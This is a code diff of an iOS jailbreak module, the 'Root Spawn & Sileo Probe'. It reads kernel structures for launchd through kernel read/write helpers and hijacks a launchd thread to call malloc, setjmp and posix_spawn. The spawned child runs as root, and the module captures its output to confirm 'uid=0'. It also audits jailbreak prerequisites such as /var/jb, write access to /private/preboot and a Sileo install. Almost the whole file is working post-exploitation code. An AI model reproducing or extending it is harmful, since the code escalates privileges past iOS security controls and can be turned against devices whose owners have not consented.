@@ -7,22 +7,22 @@
 #import "krw.h"
 
 #import <dlfcn.h>
-#import <fcntl.h>
 #import <mach/mach.h>
+#import <objc/message.h>
 #import <stddef.h>
 #import <stdint.h>
 #import <string.h>
+#import <sys/wait.h>
 #import <unistd.h>
 
 static const uint32_t kKJProcTaskOff = 0x768;
 static const uint32_t kKJTROTaskOff = 0x28;
-static const size_t kKJSpillStride = 0x50; // 80 bytes = x19..x28
 
 typedef struct {
     const char *path;
-    uint32_t mode;          // 1 = X_OK, 0 = F_OK
-    BOOL canSpawn;          // safe quick-exit CLI invocation allowed
-    const char *arg1Key;    // "version" -> use versionOff, else NULL
+    uint32_t mode;
+    BOOL canSpawn;
+    const char *arg1;
     uint32_t off;
     int32_t accRet;
 } KJPathItem;
@@ -45,7 +45,7 @@ typedef struct {
     if (self) {
         _identifier = @"stage3.jailbreak.root_spawn_probe";
         _title = @"Root Spawn & Sileo Probe";
-        _subtitle = @"posix_spawn child from launchd uid=0 + bootstrap/Sileo prerequisites audit";
+        _subtitle = @"posix_spawn child from launchd uid=0 + waitpid/stdout + preboot/Sileo audit";
         _icon = @"hammer.fill";
         _section = KPTestSectionRoot;
         _excludedFromRunAll = YES;
@@ -53,6 +53,30 @@ typedef struct {
         _statusSummary = @"Not run";
     }
     return self;
+}
+
+static BOOL KJIsSileoInstalledInWorkspace(NSString **bundleURLOut) {
+    Class wsCls = NSClassFromString(@"LSApplicationWorkspace");
+    if (!wsCls) return NO;
+    SEL defSel = NSSelectorFromString(@"defaultWorkspace");
+    SEL instSel = NSSelectorFromString(@"applicationIsInstalled:");
+    if (![wsCls respondsToSelector:defSel]) return NO;
+    id ws = ((id (*)(Class, SEL))objc_msgSend)(wsCls, defSel);
+    if (!ws || ![ws respondsToSelector:instSel]) return NO;
+    BOOL installed = ((BOOL (*)(id, SEL, NSString *))objc_msgSend)(ws, instSel, @"org.coolstar.SileoStore");
+    if (installed && bundleURLOut) {
+        Class proxyCls = NSClassFromString(@"LSApplicationProxy");
+        SEL pSel = NSSelectorFromString(@"applicationProxyForIdentifier:");
+        if (proxyCls && [proxyCls respondsToSelector:pSel]) {
+            id proxy = ((id (*)(Class, SEL, NSString *))objc_msgSend)(proxyCls, pSel, @"org.coolstar.SileoStore");
+            SEL urlSel = NSSelectorFromString(@"bundleURL");
+            if (proxy && [proxy respondsToSelector:urlSel]) {
+                NSURL *u = ((NSURL *(*)(id, SEL))objc_msgSend)(proxy, urlSel);
+                *bundleURLOut = u.path;
+            }
+        }
+    }
+    return installed;
 }
 
 - (NSString *)runReport {
@@ -140,9 +164,7 @@ typedef struct {
                 uint64_t lProcRO = launchdProc ? KPRReadKObjPtr(launchdProc + KP24A446ProcROOffset) : 0;
                 uint64_t lPrTask = lProcRO ? KPRReadKObjPtr(lProcRO + KP24A446ProcROTaskOffset) : 0;
                 uint32_t lPid = 0, lCredUid = UINT32_MAX;
-                if (launchdProc) {
-                    KPRead32(launchdProc + KP24A446ProcPidOffset, &lPid);
-                }
+                if (launchdProc) KPRead32(launchdProc + KP24A446ProcPidOffset, &lPid);
                 uint64_t lUcred = lProcRO ? KPRReadKObjPtr(lProcRO + KP24A446ProcROUcredOffset) : 0;
                 if (lUcred) KPRead32(lUcred + KP24A446UcredPosixOffset, &lCredUid);
 
@@ -157,10 +179,9 @@ typedef struct {
                     int64_t fnAdjust = 0;
                     if (taskSharedOff && localScrSlide) {
                         uint32_t tScr = 0;
-                        if (KPRRead32(launchdTask + taskSharedOff, &tScr) && tScr != 0) {
-                            if (tScr != (uint32_t)localScrSlide && tScr < 0x10000000U) {
-                                fnAdjust = (int64_t)tScr - (int64_t)(uint32_t)localScrSlide;
-                            }
+                        if (KPRRead32(launchdTask + taskSharedOff, &tScr) && tScr != 0 &&
+                            tScr != (uint32_t)localScrSlide && tScr < 0x10000000U) {
+                            fnAdjust = (int64_t)tScr - (int64_t)(uint32_t)localScrSlide;
                         }
                     }
 
@@ -172,6 +193,8 @@ typedef struct {
                         verdict = ldVerdict ?: @"LAUNCHD_SESSION_START_FAIL";
                         summary = ldSummary ?: @"launchd session start failed";
                     } else {
+                        uint64_t lbuf = 0;
+                        uint64_t freeFn = KPRTargetFn(KPRFnAddr("free"), fnAdjust);
                         BOOL ldRestored = NO;
                         @try {
                             uint64_t mallocFn = KPRTargetFn(KPRFnAddr("malloc"), fnAdjust);
@@ -179,32 +202,22 @@ typedef struct {
                             uint64_t setjmpFn = KPRTargetFn(KPRFnAddr("setjmp"), fnAdjust);
                             if (!setjmpFn) setjmpFn = KPRTargetFn(KPRFnAddr("_setjmp"), fnAdjust);
                             uint64_t accessFn = KPRTargetFn(KPRFnAddr("access"), fnAdjust);
-                            uint64_t openFn = KPRTargetFn(KPRFnAddr("open"), fnAdjust);
-                            uint64_t readFn = KPRTargetFn(KPRFnAddr("read"), fnAdjust);
-                            uint64_t closeFn = KPRTargetFn(KPRFnAddr("close"), fnAdjust);
-                            uint64_t usleepFn = KPRTargetFn(KPRFnAddr("usleep"), fnAdjust);
-                            uint64_t strstrFn = KPRTargetFn(KPRFnAddr("strstr"), fnAdjust);
-                            uint64_t spawnFn = KPRTargetFn(KPRFnAddr("posix_spawn"), fnAdjust);
-                            uint64_t faInitFn = KPRTargetFn(KPRFnAddr("posix_spawn_file_actions_init"), fnAdjust);
-                            uint64_t faDup2Fn = KPRTargetFn(KPRFnAddr("posix_spawn_file_actions_adddup2"), fnAdjust);
-                            uint64_t faDestFn = KPRTargetFn(KPRFnAddr("posix_spawn_file_actions_destroy"), fnAdjust);
 
                             KJPathItem items[] = {
-                                { "/usr/bin/id", 1, YES, NULL, 0, -999 },
-                                { "/bin/id", 1, YES, NULL, 0, -999 },
-                                { "/usr/bin/env", 1, YES, NULL, 0, -999 },
-                                { "/usr/bin/uname", 1, YES, NULL, 0, -999 },
-                                { "/usr/bin/true", 1, YES, NULL, 0, -999 },
-                                { "/bin/true", 1, YES, NULL, 0, -999 },
-                                { "/sbin/launchctl", 1, YES, "version", 0, -999 },
-                                { "/bin/launchctl", 1, YES, "version", 0, -999 },
-                                { "/usr/bin/launchctl", 1, YES, "version", 0, -999 },
-                                { "/var/jb", 0, NO, NULL, 0, -999 },
-                                { "/private/preboot", 0, NO, NULL, 0, -999 },
-                                { "/bin/sh", 1, NO, NULL, 0, -999 },
-                                { "/usr/bin/dpkg", 1, NO, NULL, 0, -999 },
-                                { "/usr/bin/apt", 1, NO, NULL, 0, -999 },
-                                { "/usr/libexec/xpcproxy", 1, NO, NULL, 0, -999 },
+                                { "/usr/bin/id", X_OK, YES, NULL, 0, -999 },
+                                { "/bin/id", X_OK, YES, NULL, 0, -999 },
+                                { "/usr/bin/env", X_OK, YES, NULL, 0, -999 },
+                                { "/usr/bin/uname", X_OK, YES, NULL, 0, -999 },
+                                { "/sbin/launchctl", X_OK, YES, "version", 0, -999 },
+                                { "/bin/launchctl", X_OK, YES, "version", 0, -999 },
+                                { "/var/jb", F_OK, NO, NULL, 0, -999 },
+                                { "/private/preboot", F_OK, NO, NULL, 0, -999 },
+                                { "/private/preboot", W_OK, NO, NULL, 0, -999 },
+                                { "/var/jb/Applications/Sileo.app/Sileo", X_OK, NO, NULL, 0, -999 },
+                                { "/bin/sh", X_OK, NO, NULL, 0, -999 },
+                                { "/usr/bin/dpkg", X_OK, NO, NULL, 0, -999 },
+                                { "/usr/bin/apt", X_OK, NO, NULL, 0, -999 },
+                                { "/usr/libexec/xpcproxy", X_OK, NO, NULL, 0, -999 },
                             };
                             const int nItems = (int)(sizeof(items) / sizeof(items[0]));
 
@@ -214,6 +227,9 @@ typedef struct {
                             BOOL helperLocalExists = [NSFileManager.defaultManager fileExistsAtPath:helperPathObj];
                             [report appendFormat:@"bundle kphelper: path=%s localExists=%d strlen=%zu\n",
                              helperCPath, helperLocalExists, helperCLen];
+
+                            NSString *docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject
+                                ?: NSTemporaryDirectory();
 
                             uint8_t strBuf[640];
                             memset(strBuf, 0, sizeof(strBuf));
@@ -226,67 +242,33 @@ typedef struct {
                                 memcpy(strBuf + spOff, items[i].path, sl);
                                 spOff += sl;
                             }
-                            size_t outPathOff = spOff, versionOff = 0, uid0Off = 0, rootStrOff = 0;
-                            if (strFit && spOff + 48 + 16 + 16 + 16 <= sizeof(strBuf)) {
-                                const char *outPath = "/private/var/root/kp6_spawn_child.txt";
-                                size_t ol = strlen(outPath) + 1;
-                                outPathOff = spOff;
-                                memcpy(strBuf + spOff, outPath, ol); spOff += ol;
-
-                                versionOff = (uint32_t)spOff;
-                                memcpy(strBuf + spOff, "version", sizeof("version")); spOff += sizeof("version");
-
-                                uid0Off = spOff;
-                                memcpy(strBuf + spOff, "uid=0", sizeof("uid=0")); spOff += sizeof("uid=0");
-
-                                rootStrOff = spOff;
-                                memcpy(strBuf + spOff, "root", sizeof("root")); spOff += sizeof("root");
+                            uint32_t versionOff = (uint32_t)spOff;
+                            if (strFit && spOff + sizeof("version") <= sizeof(strBuf)) {
+                                memcpy(strBuf + spOff, "version", sizeof("version"));
+                                spOff += sizeof("version");
                             } else {
                                 strFit = NO;
                             }
 
-                            int nStrChunks = (int)((spOff + kKJSpillStride - 1) / kKJSpillStride);
-                            if (nStrChunks > 8) strFit = NO;
+                            BOOL helperStrFit = (helperCLen > 1 && helperCLen <= 320);
 
-                            BOOL helperStrFit = (helperCLen > 1 && helperCLen <= 160);
-                            uint8_t helperBuf[160];
-                            memset(helperBuf, 0, sizeof(helperBuf));
-                            if (helperStrFit) {
-                                memcpy(helperBuf, helperCPath, helperCLen);
-                            }
-
-                            uint64_t lbuf = 0;
                             uint64_t ma[1] = { 0x8000 };
-                            BOOL lmallocOK = KPRSessionCall(&ls, mallocFn, ma, 1,
-                                NULL, 0, 6000, &lbuf, report, "sp.malloc") &&
+                            BOOL lmallocOK = KPRSessionCall(&ls, mallocFn, ma, 1, NULL, 0, 6000, &lbuf, report, "sp.malloc") &&
                                 KPRIsPlausibleUserPtr(lbuf);
+                            if (!lmallocOK) lbuf = 0;
 
                             BOOL planted = lmallocOK && strFit;
                             if (planted) {
                                 uint64_t msArgs[3] = { lbuf, 0, 0x8000 };
                                 uint64_t msRet = 0;
-                                planted = KPRSessionCall(&ls, memsetFn, msArgs, 3,
-                                    NULL, 0, 6000, &msRet, report, "sp.memset_buf") && msRet == lbuf;
+                                planted = KPRSessionCall(&ls, memsetFn, msArgs, 3, NULL, 0, 6000, &msRet, report, "sp.memset_buf") && msRet == lbuf;
                             }
-                            for (int i = 0; i < nStrChunks && planted; i++) {
-                                uint64_t data[10];
-                                uint64_t a1[1] = { lbuf + (uint64_t)i * kKJSpillStride };
-                                memcpy(data, strBuf + (size_t)i * kKJSpillStride, sizeof(data));
-                                uint64_t sret = 0;
-                                planted = KPRSessionCall(&ls, setjmpFn, a1, 1,
-                                    data, 10, 6000, &sret, report, "sp.setjmp_str");
+                            if (planted) {
+                                planted = KPRPlantBytes(&ls, setjmpFn, lbuf, strBuf, spOff, report, "sp.plant_table");
                             }
-
                             uint64_t helperPathAddr = lbuf + 0x2000;
-                            if (planted && helperStrFit && setjmpFn) {
-                                for (int i = 0; i < 2 && planted; i++) {
-                                    uint64_t hdata[10];
-                                    uint64_t ha[1] = { helperPathAddr + (uint64_t)i * kKJSpillStride };
-                                    memcpy(hdata, helperBuf + (size_t)i * kKJSpillStride, sizeof(hdata));
-                                    uint64_t hsret = 0;
-                                    planted = KPRSessionCall(&ls, setjmpFn, ha, 1,
-                                        hdata, 10, 6000, &hsret, report, "sp.setjmp_helper_path");
-                                }
+                            if (planted && helperStrFit) {
+                                planted = KPRPlantString(&ls, setjmpFn, helperPathAddr, helperCPath, report, "sp.plant_helper");
                             }
 
                             if (!planted) {
@@ -299,8 +281,7 @@ typedef struct {
                                 for (int i = 0; i < nItems; i++) {
                                     uint64_t aa[2] = { lbuf + items[i].off, items[i].mode };
                                     uint64_t rr = 0;
-                                    BOOL aok = KPRSessionCall(&ls, accessFn, aa, 2,
-                                        NULL, 0, 5000, &rr, report, "sp.access");
+                                    BOOL aok = KPRSessionCall(&ls, accessFn, aa, 2, NULL, 0, 5000, &rr, report, "sp.access");
                                     items[i].accRet = aok ? KPRRetInt32(rr) : -999;
                                     [report appendFormat:@"  [%s] mode=%u -> %d\n",
                                      items[i].path, items[i].mode, items[i].accRet];
@@ -309,13 +290,13 @@ typedef struct {
 
                                 int32_t helperAccRet = -999;
                                 if (accessLoopOK && helperStrFit) {
-                                    uint64_t haa[2] = { helperPathAddr, 1 };
+                                    uint64_t haa[2] = { helperPathAddr, X_OK };
                                     uint64_t hrr = 0;
-                                    BOOL haok = KPRSessionCall(&ls, accessFn, haa, 2,
-                                        NULL, 0, 5000, &hrr, report, "sp.access_helper");
-                                    helperAccRet = haok ? KPRRetInt32(hrr) : -999;
+                                    if (KPRSessionCall(&ls, accessFn, haa, 2, NULL, 0, 5000, &hrr, report, "sp.access_helper")) {
+                                        helperAccRet = KPRRetInt32(hrr);
+                                    }
                                 }
-                                [report appendFormat:@"  [bundle kphelper] mode=1 -> %d\n", helperAccRet];
+                                [report appendFormat:@"  [bundle kphelper] mode=%d -> %d\n", X_OK, helperAccRet];
 
                                 if (!accessLoopOK) {
                                     verdict = @"ACCESS_LOOP_ABORTED";
@@ -331,152 +312,75 @@ typedef struct {
                                             }
                                         }
                                     }
-                                    [report appendFormat:@"Selected spawn candidate useHelper=%d index=%d\n",
-                                     useHelper, bestIdx];
+                                    [report appendFormat:@"Selected spawn candidate useHelper=%d index=%d\n", useHelper, bestIdx];
 
                                     if (!useHelper && bestIdx < 0) {
                                         verdict = @"NO_SPAWN_CANDIDATE_BINARY";
-                                        summary = @"No known CLI binary with X_OK found; access table saved";
+                                        summary = @"No CLI binary with X_OK found; access table saved";
                                     } else {
-                                        uint64_t lbufBase = lbuf;
-                                        uint64_t pathAddr = useHelper ? helperPathAddr : (lbufBase + items[bestIdx].off);
-                                        uint64_t arg1Addr = (!useHelper && items[bestIdx].arg1Key) ? (lbufBase + versionOff) : 0;
-                                        uint64_t argvAddr = lbufBase + 0x520;
-                                        uint64_t envpAddr = lbufBase + 0x700;
-                                        uint64_t pidOutAddr = lbufBase + 0x500;
-                                        uint64_t faAddr = lbufBase + 0x510;
-                                        uint64_t outPathAddr = lbufBase + outPathOff;
-                                        uint64_t readBufAddr = lbufBase + 0x800;
+                                        uint64_t pathAddr = useHelper ? helperPathAddr : (lbuf + items[bestIdx].off);
+                                        uint64_t arg1Addr = (!useHelper && items[bestIdx].arg1) ? (lbuf + versionOff) : 0;
+                                        uint64_t extra[1] = { arg1Addr };
 
-                                        uint64_t argvData[10];
-                                        memset(argvData, 0, sizeof(argvData));
-                                        argvData[0] = pathAddr;
-                                        argvData[1] = arg1Addr;
-                                        uint64_t avArgs[1] = { argvAddr };
-                                        uint64_t avRet = 0;
-                                        BOOL argvOK = setjmpFn &&
-                                            KPRSessionCall(&ls, setjmpFn, avArgs, 1,
-                                                argvData, 10, 6000, &avRet, report, "sp.setjmp_argv");
+                                        KPRSpawnResult sr;
+                                        KPRLaunchdSpawnAndCapture(&ls, fnAdjust, lbuf + 0x4000, pathAddr,
+                                                                  arg1Addr ? extra : NULL, arg1Addr ? 1 : 0,
+                                                                  docsDir, @"spawn", 2500, YES, &sr, report);
 
-                                        int32_t outFd = -1, faInitRet = -1, dup1Ret = -1, dup2Ret = -1;
-                                        int32_t spRet = -999, cInt = -999, faDestRet = -999;
-                                        BOOL spawnCalled = NO;
-                                        int64_t nread = -1;
-                                        BOOL uid0Found = NO, rootFound = NO;
-
-                                        if (argvOK && openFn && closeFn) {
-                                            uint64_t oa[3] = { outPathAddr, (uint64_t)(O_WRONLY | O_CREAT | O_TRUNC), 0644 };
-                                            uint64_t fdRaw = 0;
-                                            if (KPRSessionCall(&ls, openFn, oa, 3, NULL, 0, 6000, &fdRaw, report, "sp.open_out")) {
-                                                outFd = KPRRetInt32(fdRaw);
-                                            }
-                                            if (outFd >= 0 && faInitFn && faDup2Fn && faDestFn && spawnFn) {
-                                                uint64_t ia[1] = { faAddr };
-                                                uint64_t ir = 0;
-                                                faInitRet = KPRSessionCall(&ls, faInitFn, ia, 1, NULL, 0, 6000, &ir, report, "sp.fa_init") ? KPRRetInt32(ir) : -1;
-
-                                                uint64_t d1a[3] = { faAddr, (uint64_t)outFd, 1 };
-                                                uint64_t d1r = 0;
-                                                if (faInitRet == 0) {
-                                                    dup1Ret = KPRSessionCall(&ls, faDup2Fn, d1a, 3, NULL, 0, 6000, &d1r, report, "sp.fa_dup2_1") ? KPRRetInt32(d1r) : -1;
-                                                }
-                                                uint64_t d2a[3] = { faAddr, (uint64_t)outFd, 2 };
-                                                uint64_t d2r = 0;
-                                                if (dup1Ret == 0) {
-                                                    dup2Ret = KPRSessionCall(&ls, faDup2Fn, d2a, 3, NULL, 0, 6000, &d2r, report, "sp.fa_dup2_2") ? KPRRetInt32(d2r) : -1;
-                                                }
-
-                                                if (dup2Ret == 0) {
-                                                    uint64_t spArgs[6] = { pidOutAddr, pathAddr, faAddr, 0, argvAddr, envpAddr };
-                                                    uint64_t spRaw = 0;
-                                                    spawnCalled = KPRSessionCall(&ls, spawnFn, spArgs, 6, NULL, 0, 8000, &spRaw, report, "sp.posix_spawn");
-                                                    if (spawnCalled) spRet = KPRRetInt32(spRaw);
-                                                }
-
-                                                uint64_t faDa[1] = { faAddr };
-                                                uint64_t faDr = 0;
-                                                faDestRet = KPRSessionCall(&ls, faDestFn, faDa, 1, NULL, 0, 6000, &faDr, report, "sp.fa_destroy") ? KPRRetInt32(faDr) : -1;
-
-                                                uint64_t ca[1] = { (uint64_t)outFd };
-                                                uint64_t cr = 0;
-                                                cInt = KPRSessionCall(&ls, closeFn, ca, 1, NULL, 0, 6000, &cr, report, "sp.close_out") ? KPRRetInt32(cr) : -999;
-                                            } else if (outFd >= 0) {
-                                                uint64_t ca[1] = { (uint64_t)outFd };
-                                                uint64_t cr = 0;
-                                                cInt = KPRSessionCall(&ls, closeFn, ca, 1, NULL, 0, 6000, &cr, report, "sp.close_out_no_fa") ? KPRRetInt32(cr) : -999;
-                                            }
-
-                                            if (spawnCalled && spRet == 0) {
-                                                uint64_t ua[1] = { 250000 };
-                                                uint64_t ur = 0;
-                                                KPRSessionCall(&ls, usleepFn, ua, 1, NULL, 0, 6000, &ur, report, "sp.usleep250ms");
-
-                                                uint64_t roa[3] = { outPathAddr, O_RDONLY, 0 };
-                                                uint64_t rfdRaw = 0;
-                                                if (KPRSessionCall(&ls, openFn, roa, 2, NULL, 0, 6000, &rfdRaw, report, "sp.open_read")) {
-                                                    int32_t rfd = KPRRetInt32(rfdRaw);
-                                                    if (rfd >= 0) {
-                                                        uint64_t msa[3] = { readBufAddr, 0, 1024 };
-                                                        uint64_t msr = 0;
-                                                        KPRSessionCall(&ls, memsetFn, msa, 3, NULL, 0, 6000, &msr, report, "sp.memset_readbuf");
-
-                                                        uint64_t ra[3] = { (uint64_t)rfd, readBufAddr, 900 };
-                                                        uint64_t nrRaw = 0;
-                                                        BOOL rdOK = KPRSessionCall(&ls, readFn, ra, 3, NULL, 0, 6000, &nrRaw, report, "sp.read_out");
-                                                        nread = rdOK ? (int64_t)nrRaw : -1;
-
-                                                        uint64_t rca[1] = { (uint64_t)rfd };
-                                                        uint64_t rcr = 0;
-                                                        KPRSessionCall(&ls, closeFn, rca, 1, NULL, 0, 6000, &rcr, report, "sp.close_in");
-
-                                                        if (nread > 0 && strstrFn) {
-                                                            uint64_t sa[2] = { readBufAddr, lbufBase + uid0Off };
-                                                            uint64_t sr1 = 0;
-                                                            if (KPRSessionCall(&ls, strstrFn, sa, 2, NULL, 0, 6000, &sr1, report, "sp.strstr_uid0")) {
-                                                                uid0Found = (sr1 != 0);
-                                                            }
-                                                            uint64_t sa2[2] = { readBufAddr, lbufBase + rootStrOff };
-                                                            uint64_t sr2 = 0;
-                                                            if (KPRSessionCall(&ls, strstrFn, sa2, 2, NULL, 0, 6000, &sr2, report, "sp.strstr_root")) {
-                                                                rootFound = (sr2 != 0);
-                                                            }
-                                                        }
-                                                    }
-                                                }
-                                            }
+                                        if (lbuf && freeFn) {
+                                            uint64_t fa[1] = { lbuf };
+                                            uint64_t fr = 0;
+                                            KPRSessionCall(&ls, freeFn, fa, 1, NULL, 0, 5000, &fr, report, "sp.free_lbuf");
+                                            lbuf = 0;
                                         }
-
                                         ldRestored = KPRSessionStop(&ls, report, "spawn-ld");
 
+                                        BOOL exitedZero = sr.haveWait && WIFEXITED(sr.waitStatus) && (WEXITSTATUS(sr.waitStatus) == 0);
+                                        BOOL killedSig = sr.haveWait && WIFSIGNALED(sr.waitStatus);
+                                        int exitCode = (sr.haveWait && WIFEXITED(sr.waitStatus)) ? WEXITSTATUS(sr.waitStatus) : -1;
+                                        int termSig = killedSig ? WTERMSIG(sr.waitStatus) : 0;
+                                        BOOL uid0Found = [sr.childOutput containsString:@"uid=0"];
+
                                         [report appendFormat:@"\nSPAWN SUMMARY:\n"
-                                          "  outFd=%d close=%d\n"
-                                          "  faInit=%d dup1=%d dup2=%d faDestroy=%d\n"
-                                          "  posix_spawn called=%d ret=%d (0=OK)\n"
-                                          "  child output nread=%lld bytes, contains 'uid=0'=%d, 'root'=%d\n"
+                                          "  posix_spawn called=%d ret=%d (%s)\n"
+                                          "  childPid=%d haveWait=%d stillRunning=%d rawStatus=0x%x (exit=%d sig=%d)\n"
+                                          "  child output (%lu chars):\n%@\n"
                                           "  launchd thread restore clean=%d\n"
                                           "  app uid=%d (unchanged; child was spawned from launchd)\n",
-                                         outFd, cInt, faInitRet, dup1Ret, dup2Ret, faDestRet,
-                                         spawnCalled, spRet, (long long)nread, uid0Found, rootFound,
+                                         sr.called, sr.spawnRet,
+                                         (sr.spawnRet >= 0) ? strerror(sr.spawnRet) : "call-failed",
+                                         (int)sr.childPid, sr.haveWait, sr.stillRunning, sr.waitStatus,
+                                         exitCode, termSig, (unsigned long)sr.childOutput.length,
+                                         sr.childOutput.length ? sr.childOutput : @"(empty)",
                                          ldRestored, getuid()];
 
-                                        if (spawnCalled && spRet == 0 && uid0Found && ldRestored) {
+                                        if (sr.called && sr.spawnRet == 0 && uid0Found && exitedZero && ldRestored) {
                                             verdict = @"ROOT_SPAWN_UID0_PROVEN";
-                                            summary = @"Root child proven: posix_spawn OK + uid=0 output";
-                                        } else if (spawnCalled && spRet == 0) {
+                                            summary = [NSString stringWithFormat:@"Root child pid=%d exit=0 + uid=0 OK", (int)sr.childPid];
+                                        } else if (sr.called && sr.spawnRet == 0 && killedSig) {
+                                            verdict = @"ROOT_SPAWN_SIGNALED";
+                                            summary = [NSString stringWithFormat:@"Child pid=%d killed by signal %d (rst=%d)",
+                                                (int)sr.childPid, termSig, ldRestored];
+                                        } else if (sr.called && sr.spawnRet == 0) {
                                             verdict = @"ROOT_SPAWN_PROCESS_CREATED";
-                                            summary = [NSString stringWithFormat:
-                                                @"posix_spawn OK from launchd (nread=%lld uid0Str=%d rst=%d)",
-                                                (long long)nread, uid0Found, ldRestored];
+                                            summary = [NSString stringWithFormat:@"posix_spawn ret=0 pid=%d exit=%d sig=%d uid0=%d (rst=%d)",
+                                                (int)sr.childPid, exitCode, termSig, uid0Found, ldRestored];
                                         } else {
                                             verdict = @"ROOT_SPAWN_POSIX_SPAWN_FAIL";
-                                            summary = [NSString stringWithFormat:
-                                                @"posix_spawn failed ret=%d (rst=%d)", spRet, ldRestored];
+                                            summary = [NSString stringWithFormat:@"posix_spawn failed ret=%d (%s)",
+                                                sr.spawnRet, (sr.spawnRet >= 0) ? strerror(sr.spawnRet) : "err"];
                                         }
                                     }
                                 }
                             }
                         } @finally {
                             if (ls.active) {
+                                if (lbuf && freeFn) {
+                                    uint64_t fa[1] = { lbuf };
+                                    uint64_t fr = 0;
+                                    KPRSessionCall(&ls, freeFn, fa, 1, NULL, 0, 5000, &fr, report, "sp.free_finally");
+                                    lbuf = 0;
+                                }
                                 ldRestored = KPRSessionStop(&ls, report, "spawn-ld");
                                 if (!ldRestored && ![summary containsString:@"rst="]) {
                                     summary = [NSString stringWithFormat:@"%@ (rst=%d)", summary, ldRestored];
@@ -491,6 +395,9 @@ typedef struct {
         KPS3EndBulkSession(bulkActive, report);
     }
 
+    NSString *sileoBundlePath = nil;
+    BOOL sileoRegistered = KJIsSileoInstalledInWorkspace(&sileoBundlePath);
+
     typedef int (*KJCsopsFn)(pid_t, unsigned int, void *, size_t);
     KJCsopsFn csopsFn = (KJCsopsFn)dlsym(RTLD_DEFAULT, "csops");
     uint32_t csflags = 0;
@@ -499,10 +406,10 @@ typedef struct {
     BOOL hasGetTaskAllow = (KPCopySelfEntitlementValue(@"get-task-allow") != nil);
 
     [report appendFormat:@"\nSILEO / BOOTSTRAP NOTES (local app side):\n"
+      "  LSApplicationWorkspace org.coolstar.SileoStore installed=%@ path=%@\n"
       "  csops status=0x%08x (valid=%d get_task_allow=%d platform_binary=%d)\n"
-      "  entitlements: platform-application=%@ get-task-allow=%@\n"
-      "  Full Sileo requires: jailbreak bootstrap (/var/jb or /), dpkg/apt, sh/coreutils,\n"
-      "  launch constraints / trust cache acceptance for spawned binaries, and sandbox profile.\n",
+      "  entitlements: platform-application=%@ get-task-allow=%@\n",
+     sileoRegistered ? @"YES" : @"NO", sileoBundlePath ?: @"(none)",
      csOk ? csflags : 0, (csflags & 1) != 0, (csflags & 4) != 0, (csflags & 0x04000000) != 0,
      hasPlatform ? @"YES" : @"NO", hasGetTaskAllow ? @"YES" : @"NO"];
 
